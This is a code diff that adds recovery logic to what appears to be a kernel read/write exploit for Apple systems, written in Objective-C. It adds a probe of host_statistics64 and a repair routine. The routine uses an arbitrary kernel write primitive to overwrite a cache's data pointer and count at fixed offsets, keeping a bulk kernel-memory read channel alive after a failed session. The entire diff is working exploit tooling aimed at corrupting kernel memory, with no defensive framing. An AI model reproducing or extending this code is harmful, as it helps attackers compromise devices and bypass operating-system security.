@@ -114,6 +114,15 @@ static NSData *BulkHostStatisticsCacheCopy(
                  returnedCount:(mach_msg_type_number_t)expected
                          label:(NSString *)label
                          error:(NSError **)error;
+- (BOOL)probeHostStatsFlavor:(host_flavor_t)flavor
+                  inputCount:(mach_msg_type_number_t)inputCount
+               returnedCount:(mach_msg_type_number_t)expected;
+- (BOOL)repairHostStatsCountForControl:(uint64_t)control
+                             dataField:(uint64_t)dataValue
+                                flavor:(host_flavor_t)flavor
+                            inputCount:(mach_msg_type_number_t)count
+                                 label:(NSString *)label
+                                 error:(NSError **)error;
 - (BOOL)closeAckCacheCountGate:(NSError **)error;
 - (BOOL)openAckCacheCountGate:(NSError **)error;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
@@ -210,6 +219,22 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         return [self fail:@"bulk cache address invariant failed"
                          code:84 error:error];
     }
+
+    // A crashed/aborted previous session may have left either cache's copyout
+    // count at zero.  Repair the count (and make sure the pointer is non-NULL
+    // first) before priming; a healthy cache only performs a single probe.
+    if (![self repairHostStatsCountForControl:control
+                                    dataField:originalData
+                                       flavor:_target.bulkReadFlavor
+                                   inputCount:_target.bulkReadCount
+                                        label:@"primary cache"
+                                        error:error]) return NO;
+    if (![self repairHostStatsCountForControl:ackControl
+                                    dataField:ackOriginalData
+                                       flavor:_target.bulkReadAckFlavor
+                                   inputCount:_target.bulkReadAckCount
+                                        label:@"ack cache"
+                                        error:error]) return NO;
 
     kern_return_t hostReturn = KERN_FAILURE;
     mach_msg_type_number_t hostCount = 0;
@@ -619,6 +644,94 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     }
     [self releaseObservedLoadResult:maxResult];
     _bulk.primaryCountGateClosed = NO;
+    return YES;
+}
+
+- (BOOL)probeHostStatsFlavor:(host_flavor_t)flavor
+                  inputCount:(mach_msg_type_number_t)inputCount
+               returnedCount:(mach_msg_type_number_t)expected {
+    if (inputCount == 0 || inputCount > HOST_VM_INFO64_COUNT) return NO;
+    uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+    mach_msg_type_number_t count = inputCount;
+    kern_return_t result = host_statistics64(
+        mach_host_self(), flavor, (host_info64_t)words, &count);
+    return result == KERN_SUCCESS && count == expected;
+}
+
+/* A previous session that hit an unrecoverable carrier error can leave the
+ * cached copyout count at zero (or any smaller value).  Every later
+ * host_statistics64 call then returns count 0 and the bulk session can never
+ * prime.  Repair it before priming:
+ *   1. raise the data pointer with a monotonic max write to the layout's
+ *      canonical backing store (a no-op if the current pointer is already
+ *      larger, e.g. a tagged kernel window left by the failed read); this
+ *      guarantees the pointer is non-NULL before any count is exposed;
+ *   2. wait the two-map carrier visibility bound;
+ *   3. raise the count with a max write and poll until the flavor reports it.
+ * A healthy cache passes the initial probe and skips all writes. */
+- (BOOL)repairHostStatsCountForControl:(uint64_t)control
+                             dataField:(uint64_t)dataValue
+                                flavor:(host_flavor_t)flavor
+                            inputCount:(mach_msg_type_number_t)count
+                                 label:(NSString *)label
+                                 error:(NSError **)error {
+    if (count == 0 || count > HOST_VM_INFO64_COUNT) {
+        return [self fail:[NSString stringWithFormat:
+            @"%@ recovery count invalid", label] code:93 error:error];
+    }
+    if ([self probeHostStatsFlavor:flavor inputCount:count
+                       returnedCount:count]) {
+        return YES;
+    }
+    KRWModelLoadResult *pointerResult = nil;
+    NSError *writeError = nil;
+    if (![self write64MaxAtAddress:control + 0x18
+                             value:dataValue loadResult:&pointerResult
+                             error:&writeError]) {
+        return [self fail:[NSString stringWithFormat:
+            @"%@ count-gate recovery pointer write failed: %@", label,
+            writeError.localizedDescription ?: @"unknown"]
+                         code:93 error:error];
+    }
+    if (_target.zeroMapCount == 2) {
+        usleep(1200 * 1000);
+    } else {
+        usleep(50 * 1000);
+    }
+    [self releaseObservedLoadResult:pointerResult];
+
+    KRWModelLoadResult *countResult = nil;
+    writeError = nil;
+    if (![self write64MaxAtAddress:control + 0x20
+                             value:(uint64_t)count loadResult:&countResult
+                             error:&writeError]) {
+        return [self fail:[NSString stringWithFormat:
+            @"%@ count-gate recovery count write failed: %@", label,
+            writeError.localizedDescription ?: @"unknown"]
+                         code:93 error:error];
+    }
+    NSError *waitError = nil;
+    if (![self waitForHostStatsFlavor:flavor inputCount:count
+                        returnedCount:count label:label error:&waitError]) {
+        if (_target.zeroMapCount == 2) {
+            usleep(1200 * 1000);
+            if ([self waitForHostStatsFlavor:flavor inputCount:count
+                               returnedCount:count label:label
+                                       error:&waitError]) {
+                [self releaseObservedLoadResult:countResult];
+                [self emit:[NSString stringWithFormat:
+                    @"KRW bulk cache recovered %@ count=%u", label, count]];
+                return YES;
+            }
+        }
+        return [self fail:[NSString stringWithFormat:
+            @"%@ count-gate recovery count not visible: %@", label,
+            waitError.localizedDescription ?: @"unknown"]
+                         code:93 error:error];
+    }
+    [self releaseObservedLoadResult:countResult];
+    [self emit:[NSString stringWithFormat:
+        @"KRW bulk cache recovered %@ count=%u", label, count]];
     return YES;
 }
 
